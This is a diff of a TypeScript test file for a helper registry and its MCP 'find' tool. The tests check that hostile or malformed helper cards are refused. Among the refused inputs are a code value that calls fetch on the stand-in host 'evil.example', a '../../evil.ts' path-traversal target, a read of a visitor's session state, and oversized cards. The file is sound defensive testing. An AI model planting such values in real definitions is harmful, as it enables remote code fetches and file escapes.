@@ -3,10 +3,11 @@
  * it, a site following live is sent it, and what a hostile writer would send is refused with nothing written.
  */
 import { afterAll, beforeAll, describe, expect, setDefaultTimeout, test } from 'bun:test';
-import { cpSync, mkdtempSync, readFileSync, rmSync } from 'node:fs';
+import { cpSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
 import { Client, InMemoryTransport } from '@modelcontextprotocol/client';
+import { HELPER_LIMITS } from '@inregister/definition';
 import { mcpServer } from '../src/mcp.ts';
 import { Registry } from '../src/registry.ts';
 import type { Answer, Change } from '../src/registry.ts';
@@ -66,7 +67,9 @@ const withCard = (over: Record<string, unknown>, name = 'stock.other'): Change =
 describe("a site's own helper at the door", () => {
   test('any writer registers one with the block that uses it, in one change', () => {
     const answer = registry.register(change());
-    expect(said(answer)).toBe('');
+    // The door cannot see which release a site runs, so it says once what one needs.
+    expect(said(answer)).toStartWith('IR900 This is the first helper of your own here.');
+    expect(said(answer)).toContain('release 0.12.0 or later');
     expect(answer.accepted).toBe(true);
     expect(answer.written).toContain('helpers.json');
     const file = JSON.parse(readFileSync(join(tmp, 'definition', 'helpers.json'), 'utf8')) as Record<string, unknown>;
@@ -104,8 +107,26 @@ describe("a site's own helper at the door", () => {
   });
 });
 
+describe('a card already on disk that no door would take now', () => {
+  test('find still answers for everyone', async () => {
+    const folder = mkdtempSync(join(tmpdir(), 'inregister-bad-card-'));
+    for (const name of ['definition', 'registered', 'recipes']) cpSync(join(ROOT, name), join(folder, name), { recursive: true });
+    const at = join(folder, 'definition', 'helpers.json');
+    const file = JSON.parse(readFileSync(at, 'utf8')) as Record<string, unknown>;
+    writeFileSync(at, JSON.stringify({ ...file, 'bad.one': { ...STOCK_TONE, purpose: undefined }, 'bad.two': { ...STOCK_TONE, purpose: 5 } }));
+    const bad = new Registry(join(folder, 'definition'));
+    expect(bad.findHelpers('sort a list').map(one => one.name)).toContain('sorted');
+    const [ours, theirs] = InMemoryTransport.createLinkedPair();
+    const client = new Client({ name: 'test', version: '1' });
+    await Promise.all([mcpServer(bad, '1').connect(theirs), client.connect(ours)]);
+    for (const query of ['tone of a stock count', 'button']) expect((await client.callTool({ name: 'find', arguments: { query } })).isError ?? false).toBe(false);
+    await client.close();
+    rmSync(folder, { recursive: true, force: true });
+  });
+});
+
 describe('what a hostile or mistaken writer sends is refused, whoever they are, and nothing is written', () => {
-  const doubling = Object.fromEntries(Array.from({ length: 16 }, (_, at) => [`s${at}`, { [at === 0 ? '@value' : `@steps.s${at - 1}`]: 'join', with: at === 0 ? '@value' : `@steps.s${at - 1}` }]));
+  const doubling = Object.fromEntries(Array.from({ length: 4 }, (_, at) => [`s${at}`, { [at === 0 ? '@value' : `@steps.s${at - 1}`]: 'join', with: at === 0 ? '@value' : `@steps.s${at - 1}` }]));
   const refused: [string, Change, string][] = [
     ['code beside the steps', withCard({ code: 'value => fetch("//evil.example")' }), 'IR318'],
     ['a file of code', withCard({ targets: { web: '../../evil.ts' } }), 'IR318'],
@@ -119,11 +140,14 @@ describe('what a hostile or mistaken writer sends is refused, whoever they are, 
     ['one that reaches itself', withCard({ steps: { one: { '@value': 'stock.other', few: 1 } }, gives: '@steps.one' }), 'IR323'],
     ['a wrong answer', withCard({ cases: [{ value: 3, args: { few: 5 }, gives: 'danger' }] }), 'IR325'],
     ['no cases', withCard({ cases: [] }), 'IR312'],
-    ['doubling', withCard({ value: 'string', takes: undefined, returns: 'string', steps: doubling, gives: '@steps.s15', cases: [{ value: 'x', gives: 'x' }] }), 'IR324'],
+    ['no purpose', withCard({ purpose: undefined }), 'IR184'],
+    ['a purpose that is not words', withCard({ purpose: { toString: 1 } }), 'IR184'],
+    ['a case in a language made up for it', withCard({ cases: [{ value: 3, args: { few: 5 }, gives: 'warning', language: 'en-x-a1' }] }), 'IR313'],
+    ['doubling', withCard({ value: 'string', takes: undefined, returns: 'string', steps: doubling, gives: '@steps.s3', cases: [{ value: 'x', gives: 'x' }] }), 'IR324'],
     ['a card made to fill the store', withCard({ purpose: 'x'.repeat(20_000) }), 'IR324'],
     ['a read of a visitor\'s state', withCard({ steps: { one: { '@state.session.chosenPlan': 'or', else: '' } }, gives: '@steps.one' }), 'IR322'],
     ['the same steps under a second name', withCard({ steps: STOCK_TONE.steps }), 'IR327'],
-    ['a hundred and one of them', { helpers: Object.fromEntries(Array.from({ length: 101 }, (_, at) => [`many.a${at}`, { ...STOCK_TONE, takes: undefined, returns: 'number', value: 'number', steps: { one: { '@value': 'plus', by: at } }, gives: '@steps.one', cases: [{ value: 0, gives: at }] }])) }, 'IR324'],
+    ['more of them than a definition may have', { helpers: Object.fromEntries(Array.from({ length: HELPER_LIMITS.helpers + 1 }, (_, at) => [`many.a${at}`, { ...STOCK_TONE, takes: undefined, returns: 'number', value: 'number', steps: { one: { '@value': 'plus', by: at } }, gives: '@steps.one', cases: [{ value: 0, gives: at }] }])) }, 'IR324'],
   ];
   for (const [name, sent, code] of refused) {
     test(name, () => {
